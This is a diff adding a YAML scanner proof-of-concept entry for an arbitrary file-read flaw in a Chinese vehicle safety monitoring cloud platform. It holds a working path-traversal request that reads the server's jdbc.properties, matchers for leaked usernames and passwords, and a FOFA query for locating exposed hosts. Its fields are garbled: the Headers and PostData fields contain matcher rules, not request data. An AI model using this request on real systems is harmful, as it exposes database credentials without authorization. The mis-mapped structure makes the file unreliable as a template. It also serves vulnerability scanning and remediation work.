@@ -1,0 +1,71 @@
+Id:
+VulnIde: 'vuln-Tss-0470'
+Name: '鸿运主动安全监控云平台任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/08gps/MobileAction_downLoad.action?path=/WEB-INF/classes/config/jdbc.properties'
+    Headers: |-
+      matchers-condition: and
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - 'status_code==200 && contains(body,"[DATABASE]")'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      \u
+      .properties
+      username=
+      password=
+      driver=
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】id: hongyun-security-monitor-file-read
+  info:
+  name: 鸿运主动安全监控云平台任意文件读取漏洞
+  author: rain
+  severity: high
+  description: |
+  鸿运主动安全监控云平台存在严重漏洞，允许攻击者通过未经授权的访问，在系统中读取任意文件。攻击者可滥用此漏洞获取敏感信息，危及用户隐私和整体系统安全。成功利用漏洞可能导致未经授权的信息泄露，因此强烈建议立即修复漏洞，加强文件读取功能的输入验证和访问控制，以限制仅授权用户能够执行此操作。
+  metadata:
+  fofa-query: body="./open/webApi.html"
+
+  http:
+  - raw:
+  - |
+  GET /08gps/MobileAction_downLoad.action?path=/WEB-INF/classes/config/jdbc.properties HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+  Accept-Language: zh-CN,zh;q=0.9
+  Sec-Fetch-Site: same-origin
+  matchers-condition: and
+  matchers:
+  - type: dsl
+  dsl:
+  - 'status_code==200 && contains(body,"[DATABASE]")'
+  【判定依据】响应体出现 `\u`、`.properties`、`username=`、`password=`、`driver=`（Java properties 配置行（键值前缀/中文转义））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-6506）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
